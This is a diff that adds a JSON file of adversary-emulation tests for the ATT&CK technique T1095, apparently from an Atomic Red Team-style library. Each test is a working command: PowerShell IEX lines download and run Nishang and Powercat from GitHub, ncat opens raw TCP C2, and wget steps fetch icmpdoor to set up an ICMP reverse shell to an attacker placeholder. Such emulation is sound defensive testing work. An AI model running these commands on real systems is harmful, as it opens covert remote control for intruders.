@@ -1,0 +1,31 @@
+{
+  "ID": "T1095",
+  "Title": "Non-Application Layer Protocol",
+  "Description": "This technique demonstrates how adversaries can establish command-and-control communication channels using non-application layer protocols such as ICMP or raw TCP/netcat-style connections to evade traditional network monitoring.",
+  "atomic_tests": [
+    {
+      "title": "ICMP C2",
+      "auto_generated_guid": "0268e63c-e244-42db-bef7-72a9e59fc1fc",
+      "description": "Downloads and invokes a Nishang PowerShell script to establish a command-and-control session over ICMP.",
+      "command": "IEX (New-Object System.Net.WebClient).Downloadstring('https://raw.githubusercontent.com/samratashok/nishang/c75da7f91fcc356f846e09eab0cfd7f296ebf746/Shells/Invoke-PowerShellIcmp.ps1')\nInvoke-PowerShellIcmp -IPAddress #{server_ip}\n"
+    },
+    {
+      "title": "Netcat C2",
+      "auto_generated_guid": "bcf0d1c1-3f6a-4847-b1c9-7ed4ea321f37",
+      "description": "Uses ncat.exe to establish a raw TCP command-and-control connection to a listening server.",
+      "command": "cmd /c \"#{ncat_exe}\" #{server_ip} #{server_port}\n"
+    },
+    {
+      "title": "Powercat C2",
+      "auto_generated_guid": "3e0e0e7f-6aa2-4a61-b61d-526c2cc9330e",
+      "description": "Downloads and invokes Powercat to establish a command-and-control connection to a listening server.",
+      "command": "IEX (New-Object System.Net.Webclient).Downloadstring('https://raw.githubusercontent.com/besimorhino/powercat/ff755efeb2abc3f02fa0640cd01b87c4a59d6bb5/powercat.ps1')\npowercat -c #{server_ip} -p #{server_port}\n"
+    },
+    {
+      "title": "Linux ICMP Reverse Shell using icmp-cnc",
+      "auto_generated_guid": "8e139e1f-1f3a-4be7-901d-afae9738c064",
+      "description": "Downloads the icmp-cnc and icmpdoor binaries and uses them to establish an ICMP-based reverse shell between attacker and victim.",
+      "command": "1. Run the following command on both the attacker and victim machines to download the required binaries.\n\n    mkdir -p /tmp/icmpdoor && wget -P /tmp/icmpdoor https://github.com/krabelize/icmpdoor/raw/2398f7e0b8548d8ef2891089e4199ee630e84ef6/binaries/x86_64-linux/icmp-cnc https://github.com/krabelize/icmpdoor/raw/2398f7e0b8548d8ef2891089e4199ee630e84ef6/binaries/x86_64-linux/icmpdoor && chmod +x /tmp/icmpdoor/icmp-cnc /tmp/icmpdoor/icmpdoor && echo 'export PATH=$PATH:/tmp/icmpdoor' >> ~/.bashrc && source ~/.bashrc\n\n2. Start the C2 server on the attacker system to listen for incoming connections.\n\n    icmp-cnc --interface <Network Interface> --destination_ip <VICTIM-IP>\n\n3. Run the client on the victim machine.\n\n    icmpdoor --interface <Network Interface> --destination_ip <ATTACKER-IP>\n  \n4. Cleanup Command: Remove the icmpdoor directory.\n\n    rm -rf /tmp/icmpdoor\n"
+    }
+  ]
+}
